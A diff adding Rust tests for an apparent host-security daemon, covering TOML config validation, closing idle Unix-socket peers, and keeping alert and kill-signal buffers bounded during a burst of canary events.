+        assert!(!cfg.bee_shields_enabled);
+        assert_eq!(
+            cfg.ocsf_export_endpoint.as_deref(),
+            Some("https://siem.example/ocsf")
+        );
+
+        // Enforce post-disclosure .bee TTL <= 14 days guardrail in Helm TOML!
+        let bad_ttl = "[shields]\nmax_ttl_days = 30\n";
+        assert!(DaemonConfig::from_toml_str(bad_ttl).is_err());
+
+        // Enforce flat TOML backwards compatibility as well.
+        let flat = r#"
+mode = "enforce"
+trigger_sock = "/tmp/flat-trigger.sock"
+caplock_sock = "/tmp/flat-caplock.sock"
+max_collateral_ratio = 0.03
+"#;
+        let flat_cfg = DaemonConfig::from_toml_str(flat).expect("flat toml parses");
+        assert_eq!(flat_cfg.mode, DaemonMode::Enforce);
+        assert!((flat_cfg.max_collateral_ratio - 0.03).abs() < 1e-9);
+        assert_eq!(
+            flat_cfg.trigger_sock,
+            std::path::PathBuf::from("/tmp/flat-trigger.sock")
+        );
+    }
+
+    #[tokio::test]
+    async fn daemon_bounds_retained_alerts_and_closes_idle_uds_peers() {
+        let tmp = TempDir::new().expect("tempdir");
+        let trigger_sock = tmp.path().join("idle_trigger.sock");
+        let daemon = BulkheadDaemon::new(DaemonConfig {
+            mode: DaemonMode::Observe,
+            trigger_sock: trigger_sock.clone(),
+            uds_idle_timeout_secs: 1,
+            max_uds_connections: 2,
+            ..DaemonConfig::default()
+        })
+        .expect("init daemon");
+
+        // 1. Verify stalled UDS peer is cleanly closed after idle timeout (never pins tasks).
+        let server = daemon.spawn_trigger_server().expect("spawn server");
+        let idle_stream = UnixStream::connect(&trigger_sock).await.expect("connect");
+        let mut reader = BufReader::new(idle_stream);
+        let res = tokio::time::timeout(
+            std::time::Duration::from_secs(3),
+            read_ndjson_line_bounded(&mut reader),
+        )
+        .await
+        .expect("server must close idle peer within timeout")
+        .expect("clean EOF");
+        assert!(res.is_none(), "expected clean EOF from idle timeout");
+        server.shutdown().await;
+
+        // 2. Verify alert ring buffer stays strictly bounded under sustained Canary burst.
+        let now_ms = now_unix_ms();
+        let burst = MAX_RETAINED_ALERTS + 50;
+        for i in 0..burst {
+            let edge = CausalEdge {
+                ts_ns: (now_ms + i as u64).saturating_mul(1_000_000),
+                cgroup_id: 42,
+                pid_tgid: pack_pid_tgid(8000 + (i as u32 % 16)),
+                parent_pid_tgid: pack_pid_tgid(1),
+                obj_id: 0xCAFE,
+                lineage_epoch: 0x1111_2222_3333_4444,
+                taint_c: 0,
+                taint_i: TAINT_I_UNTRUSTED,
+                op_code: CausalOpCode::Canary.as_u8(),
+                flags: 0,
+                lineage_flags: 0,
+                _reserved: [0; 6],
+            };
+            let _ = daemon
+                .ingest_causal_edge(&edge, &EdgeEnrichment::default(), None)
+                .await
+                .expect("ingest canary");
+        }
+        assert_eq!(daemon.recorded_alerts().len(), MAX_RETAINED_ALERTS);
+        assert_eq!(
+            daemon.emitted_kill_signals().len(),
+            MAX_RETAINED_KILL_SIGNALS
+        );
+        let status = daemon.status_snapshot();
+        assert_eq!(status.alerts_recorded, burst as u64);
+        assert_eq!(status.kill_signals_generated, burst as u64);
+    }
+}
